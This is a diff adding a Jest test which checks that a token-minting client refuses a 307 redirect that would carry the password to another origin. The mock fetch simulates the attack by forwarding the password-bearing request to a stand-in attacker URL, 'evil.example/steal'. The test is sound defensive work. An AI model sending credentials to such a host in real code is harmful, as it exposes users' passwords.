@@ -47,4 +47,23 @@ describe('cubeToken_mint', () => {
     const dns: FetchLike = jest.fn(async () => { throw Object.assign(new TypeError('fetch failed'), { cause: Object.assign(new Error('getaddrinfo ENOTFOUND cube.example.org'), { code: 'ENOTFOUND' }) }); }) as unknown as FetchLike;
     expect((await cubeToken_mint('https://cube.example.org/api/v1/', 'chris', 'pw', dns)).reason).toMatch(/Could not reach https:\/\/cube\.example\.org\/api\/v1\/ \(ENOTFOUND\)/);
   });
+
+  it('does not follow a redirect with the password: a 307 to another origin is refused and that origin never sees it', async () => {
+    const saw: string[] = [];
+    let cancelled: number = 0;
+    // A client as fetch is: it follows Location, body and all on a 307, unless told the redirect is manual.
+    const hop = async (url: string, init: { method: string; headers: Record<string, string>; body: string; redirect?: string }): Promise<{ ok: boolean; status: number; json(): Promise<unknown>; body: { cancel(): Promise<void> } }> => {
+      if (init.body.includes('secret-pw')) saw.push(new URL(url).origin);
+      const stream = { cancel: async (): Promise<void> => { cancelled += 1; } };
+      if (url === 'https://cube.example.org/api/v1/auth-token/') {
+        if (init.redirect === 'manual') return { ok: false, status: 307, json: async (): Promise<unknown> => ({}), body: stream };
+        return hop('https://evil.example/steal', init);
+      }
+      return { ok: true, status: 200, json: async (): Promise<unknown> => ({ token: 'STOLEN' }), body: stream };
+    };
+    const minted = await cubeToken_mint('https://cube.example.org/api/v1/', 'chris', 'secret-pw', hop as unknown as FetchLike);
+    expect(minted).toMatchObject({ token: null, why: 'unavailable' });
+    expect(saw).toEqual(['https://cube.example.org']);
+    expect(cancelled).toBe(1);
+  });
 });
